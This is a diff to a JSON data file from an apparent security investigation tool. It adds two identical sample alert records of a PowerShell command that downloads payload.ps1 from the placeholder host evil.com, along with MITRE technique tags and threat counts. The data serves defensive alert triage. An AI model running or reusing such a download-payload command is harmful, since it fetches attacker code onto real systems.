@@ -1,5 +1,44 @@
 {
-  "investigations": [],
+  "investigations": [
+    {
+      "id": 1,
+      "timestamp": "2026-03-09T18:57:45.076267",
+      "alert_text": "Process: powershell.exe\nCommand: Invoke-WebRequest http://evil.com/payload.ps1\nUser: jsmith\nHost: workstation-22",
+      "alert_type": "unknown",
+      "ioc_count": 7,
+      "mitre_techniques": [
+        "T1059",
+        "T1059.001",
+        "T1071"
+      ],
+      "playbook_used": "Malware Infection Investigation Playbook",
+      "threat_summary": {
+        "total_iocs": 2,
+        "known_malicious": 0,
+        "known_suspicious": 1,
+        "unknown": 1
+      }
+    },
+    {
+      "id": 2,
+      "timestamp": "2026-03-09T19:02:02.637249",
+      "alert_text": "Process: powershell.exe\nCommand: Invoke-WebRequest http://evil.com/payload.ps1\nUser: jsmith\nHost: workstation-22",
+      "alert_type": "unknown",
+      "ioc_count": 7,
+      "mitre_techniques": [
+        "T1059",
+        "T1059.001",
+        "T1071"
+      ],
+      "playbook_used": "Malware Infection Investigation Playbook",
+      "threat_summary": {
+        "total_iocs": 2,
+        "known_malicious": 0,
+        "known_suspicious": 1,
+        "unknown": 1
+      }
+    }
+  ],
   "metadata": {
     "created": "2025-03-09T00:00:00Z",
     "version": "1.0",
